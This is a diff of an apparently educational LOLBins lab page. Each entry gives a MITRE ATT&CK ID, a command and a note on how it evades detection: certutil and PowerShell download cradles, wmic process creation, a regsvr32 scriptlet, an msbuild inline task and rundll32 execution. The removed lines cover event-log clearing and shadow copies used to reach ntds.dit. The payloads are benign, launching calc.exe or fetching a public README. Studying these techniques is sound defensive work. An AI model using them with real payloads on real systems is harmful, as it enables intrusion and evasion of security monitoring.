@@ -97,13 +97,20 @@ This tells an attacker that this account has previously authenticated to a remot
 **MITRE ATT&CK ID:** T1105<br>
 **Run:** `certutil -urlcache -split -f https://raw.githubusercontent.com/octocat/Hello-World/master/README C:\temp\test.txt`
 <br>**Output:**<br>
+<img width="900" height="200" alt="image" src="https://github.com/user-attachments/assets/68b89572-7a17-4fe6-83b9-4b73fc74fcf4" /><br>
 **How it evades detection:**<br>
 * Signed Microsoft binary intended for certificate management, so it's rarely blocked by allowlisting, and its outbound HTTPS request blends in with normal certificate-verification traffic.
 
 ## 2. powershell.exe
 **MITRE ATT&CK ID:** T1059.001<br>
-**Run:** `powershell.exe -Command "(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/octocat/Hello-World/master/README') | Out-File C:\temp\ps_test.txt"`
+**Run:** 
+```
+powershell.exe -Command "(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/octocat/Hello-World/master/README') | Out-File C:\temp\ps_test.txt"
+# confirmation that command worked:
+dir C:\temp
+```
 <br>**Output:**<br>
+<img width="900" height="210" alt="image" src="https://github.com/user-attachments/assets/be288254-f50b-4d95-b5cd-06c66070d56b" /><br>
 **How it evades detection:**<br>
 * PowerShell can download and execute content entirely in memory without writing an executable to disk, and reflectively loaded code often bypasses signature-based antivirus that only scans files at rest.
 
@@ -111,40 +118,86 @@ This tells an attacker that this account has previously authenticated to a remot
 **MITRE ATT&CK ID:** T1047<br>
 **Run:** `wmic process call create "cmd.exe /c echo test > C:\temp\wmic_test.txt"`
 <br>**Output:**<br>
+<img width="911" height="191" alt="image" src="https://github.com/user-attachments/assets/26655784-85ae-4292-bfc2-16f6e9896e47" /><br>
 **How it evades detection:**<br>
 * `wmic process call create` spawns a new process via the WMI provider rather than a direct shell invocation, so the resulting process tree can look like it was launched by the WMI service. 
 * Changes the true parent-child relationship that EDR tools often rely on.
 
-## 4. netsh.exe 
-**MITRE ATT&CK ID:** T1112<br>
+## 4. regsvr32.exe 
+**MITRE ATT&CK ID:** T1218.010<br>
+**Create `C\temp\test.sct` with the following text:** 
+```
+<?XML version="1.0"?>
+<scriptlet>
+<registration progid="TestScriptlet" classid="{10001111-0000-0000-0000-0000FEEDACDC}">
+<script language="JScript">
+<![CDATA[
+var shell = new ActiveXObject("WScript.Shell");
+shell.Run("calc.exe");
+]]>
+</script>
+</registration>
+</scriptlet>
+```
 **Run:** 
 ```
-netsh interface portproxy add v4tov4 listenport=8888 listenaddress=127.0.0.1 connectport=80 connectaddress=127.0.0.1
-netsh interface portproxy show v4tov4
-# clean up after:
-netsh interface portproxy delete v4tov4 listenaddress=127.0.0.1 listenport=8888
+regsvr32.exe /s /n /u /i:C:\temp\test.sct scrobj.dll
+
+# clean up command:
+del C:\temp\test.sct
 ```
 **Output:**<br>
+<img width="717" height="437" alt="image" src="https://github.com/user-attachments/assets/67cc623a-75a4-4c89-b12c-7c819d7934ba" /><br>
 **How it evades detection:**<br>
-* The proxy rule is stored as a registry key rather than a running process, so there's no persistent process for EDR to flag
-* `netsh` is a routine admin tool
+* regsvr32.exe is a signed Microsoft binary meant to register COM DLLs, so it's rarely blocked by application allowlisting policies
 
-## 5. wevtutil.exe
-**MITRE ATT&CK ID:** T1070.001<br>
-**Run:** `wevtutil qe Application /c:5 /f:text`
+## 5. msbuild.exe
+**MITRE ATT&CK ID:** T1127.001 <br>
+**Create `C:\temp\test.csproj` with the following contents:** 
+```
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <Target Name="Demo">
+    <ClassExample />
+  </Target>
+  <UsingTask TaskName="ClassExample" TaskFactory="CodeTaskFactory" AssemblyFile="C:\Windows\Microsoft.NET\Framework\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll">
+    <Task>
+      <Code Type="Class" Language="cs">
+<![CDATA[
+using System;
+using Microsoft.Build.Framework;
+using Microsoft.Build.Utilities;
+public class ClassExample : Task, ITask {
+    public override bool Execute() {
+        System.Diagnostics.Process.Start("calc.exe");
+        return true;
+    }
+}
+]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>
+```
+**Run:** 
+```
+C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe C:\temp\test.csproj
+
+# clean up
+del C:\temp\test.csproj
+```
 <br>**Output:**<br>
+<br>
 **How it evades detection:**<br>
-* `wevtutil cl <logname>` is a single native command that erases an entire event log, removing the evidentiary trail of prior actions faster and more completely than manually deleting individual entries
+* 
 
-## 6. vssadmin.exe
-**MITRE ATT&CK ID:** T1006<br>
+## 6. rundll32.exe
+**MITRE ATT&CK ID:** T1218.011<br>
 **Run:** 
 ```
-vssadmin create shadow /for=C:
-vssadmin list shadows
-# clean up after:
-vssadmin delete shadows /for=C: /oldest
+rundll32.exe shell32.dll,ShellExec_RunDLL calc.exe
 ```
 **Output:**<br>
+<img width="701" height="442" alt="image" src="https://github.com/user-attachments/assets/840b6368-58ea-4745-b4be-facbac840a54" /><br>
 **How it evades detection:**<br>
-Volume Shadow Copies bypass normal file-locking protections, allowing access to files (like ntds.dit) that are otherwise locked and inaccessible while in use. Reads a point-in-time snapshot rather than the live file, so it doesn't touch the file in a way that file-access monitoring would catch.
+* It's constantly invoked by Control Panel applets and background OS functions
+* It executes a function inside an existing DLL rather than launching a standalone .exe, the actual logic never needs its own executable file
